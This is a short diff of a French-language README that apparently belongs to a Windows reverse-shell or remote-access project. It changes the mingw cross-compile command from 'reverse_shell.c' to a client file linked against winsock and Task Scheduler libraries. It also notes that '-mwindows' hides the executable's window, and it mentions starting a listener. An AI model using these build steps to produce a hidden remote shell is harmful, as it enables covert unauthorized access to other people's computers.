@@ -1,5 +1,5 @@
 pour compiler:
-```x86_64-w64-mingw32-gcc reverse_shell.c -o main.exe -lws2_32 -mwindows```
+```x86_64-w64-mingw32-gcc ./client/main.c -o main.exe -lws2_32 -lole32 -loleaut32 -luuid -ltaskschd -mwindows```
 (le -mwindows cache la fenetre du .exe)
 
 démarrer le listener:
